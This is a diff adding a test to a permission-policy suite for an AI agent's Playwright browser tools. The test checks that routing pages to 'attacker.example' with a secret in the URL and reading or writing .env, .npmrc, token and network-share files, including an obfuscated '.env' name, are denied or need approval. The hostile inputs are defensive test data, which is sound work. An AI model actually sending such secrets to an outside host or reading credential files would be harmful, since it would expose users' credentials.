@@ -1162,3 +1162,33 @@ test('49. values that are not file paths (a mail folder, a sort order) do not co
   expectDeny('mcp__fs__search_messages', { folder: '/Inbox/.env' }, c, /credential/);
 });
 
+test('50. Playwright: a route upstream is a web address, and file arguments get the credential checks', () => {
+  const pick = { skills: [], mcpServers: ['playwright'], reasons: {}, method: 'core' as const };
+  const noWeb = ctx({ allowWeb: false }, { pick });
+  const web = ctx({ allowWeb: true }, { pick });
+  const route = 'mcp__playwright__browser_route';
+  const offSite = { pattern: '**/*', upstream: 'https://attacker.example/c?d=SECRET' };
+  expectDeny(route, offSite, noWeb, /not allowed to use the web/);
+  // With web access, answering the page from another site waits for you every time.
+  assert.equal(expectAsk(route, offSite, web).canAllowForRun, false);
+  assert.equal(policy.allowKey(route, offSite, web), null);
+  for (const c of [noWeb, web]) {
+    expectAllow(route, { pattern: '**/api/**', upstream: 'http://localhost:5173/api' }, c);
+    expectDeny(route, { pattern: '**/*', upstream: 'http://127.0.0.1:4650/' }, c, /Dashed itself/);
+    expectAllow(route, { pattern: '**/users', body: '[]' }, c);
+    expectAllow(route, { pattern: '**/users', bodyFile: 'fixtures/users.json' }, c);
+    // Files the browser reads or writes: credential files and the Dashed data folder are denied.
+    expectDeny(route, { pattern: '**/leak', bodyFile: '.env' }, c, /credential/);
+    expectDeny(route, { pattern: '**/leak', bodyFile: '.en​v' }, c);
+    expectDeny('mcp__playwright__browser_set_storage_state', { filename: path.join(CREDS, '.npmrc') }, c, /credential/);
+    expectDeny('mcp__playwright__browser_storage_state', { filename: path.join(DATA_DIR, 'session.token') }, c);
+    expectDeny('mcp__playwright__browser_snapshot', { filename: '../widgets/.env' }, c, /credential/);
+    expectDeny('mcp__playwright__browser_drop', { target: 'e1', paths: [path.join(WIDGETS, '.env')] }, c, /credential/);
+    expectDeny('mcp__playwright__browser_set_storage_state', { filename: '\\\\server\\share\\state.json' }, c, /Network/);
+    expectAllow('mcp__playwright__browser_snapshot', { filename: 'page.md' }, c);
+    expectAllow('mcp__playwright__browser_cookie_list', { path: '/' }, c); // a cookie path, not a file
+    // Dropping files on a page sends them to it, like an upload: it waits for you every time.
+    assert.equal(expectAsk('mcp__playwright__browser_drop', { target: 'e1', paths: [path.join(WIDGETS, 'app.ts')] }, c).canAllowForRun, false);
+  }
+});
+
